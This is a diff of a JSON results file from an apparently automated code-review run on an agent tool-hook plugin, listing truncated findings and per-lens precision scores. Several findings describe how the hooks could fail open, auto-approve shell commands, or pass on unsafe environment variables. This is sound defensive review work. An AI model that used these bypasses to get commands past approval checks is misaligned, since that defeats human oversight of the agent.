-      "plugins/omp-token-opt/src/core.ts|security|rewriteWithRtk returns {failed:true} for already-'rtk '-prefixed commands, and core then returns requiresApproval on ori",
-      "plugins/omp-token-opt/src/core.ts|security|sanitizedEnv forwards HOME whenever absolute and outside process.cwd()/call cwd canonical roots. An attacker-set absolut",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|correctness|muse-cli.ts: payload is assigned only after JSON.parse succeeds. If JSON.parse throws, catch calls askOnOriginal(payload",
-      "plugins/omp-token-opt/src/host/muse.ts|correctness|muse.ts runMuseHook: for PreToolUse with non-object tool_input it returns askOutput({}) with empty updatedInput when sho",
-      "plugins/omp-token-opt/src/host/omp.ts|correctness|On omp (askOnToolInputRewrite=false), failed rewrites return {input: original, requiresApproval:true} from core, but omp",
-      "plugins/omp-token-opt/src/host/omp.ts|security|Chained omp auto-approve bypass: core returns {failed:true} for rtk-prefixed, rtkExtensionPresent, missing bin, non-0/3 ",
-      "|security|Chained fail-open via finite-list common-mode + exit-0 silence: core SHELL_LIKE_TOOLS/COMMAND_FIELDS (expanded in this P"
+      "plugins/omp-token-opt/hooks/muse-pre-tool|correctness|muse-cli exits 0 with empty stdout for known non-shell tools (runMuseHook returns null = no change, e.g. Read), and the ",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both hooks unset loader variables and cd to /, but leave HOME (and XDG_CONFIG_HOME) inherited when execing bun on muse-c",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both sh hooks validate a canonical trusted bun and strip loader/BUN_OPTIONS vars, but spawn that bun with fully inherite",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|check_bun validates only that the canonical dirname is trusted and the file is executable, never that the basename is bu",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|muse-cli/runMuseHook intentionally return null and print nothing for known non-shell tools (Read/Grep/Glob/Write/Edit) m",
+      "plugins/omp-token-opt/src/core.ts|correctness|The core registers its own read_span tool, but read_span is not in KNOWN_NON_SHELL_TOOLS and the fail-closed handler ret",
+      "plugins/omp-token-opt/src/core.ts|correctness|canonicalInTrustedDir (and the hooks canonical check_bun branch) require dirname(realpath(binary)) to be exactly a trust",
+      "plugins/omp-token-opt/src/core.ts|correctness|shellCommandField resolves a command-carrying field (including args) before the handler consults isKnownNonShellTool, so",
+      "plugins/omp-token-opt/src/core.ts|security|isExpansionStart omits underscore, the missing ASCII variable-name start character, so expansions such as $_ and $__x ou"
     ]
   },
   "perLens": [
@@ -464,7 +378,7 @@
     },
     {
       "lens": "ember",
-      "raised": 5,
+      "raised": 4,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -478,7 +392,7 @@
     },
     {
       "lens": "security",
-      "raised": 6,
+      "raised": 3,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -492,7 +406,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-17a3ab497940",
+    "runId": "ci-swcstudiospace/ultrathink-531-7e5001f3a07d",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
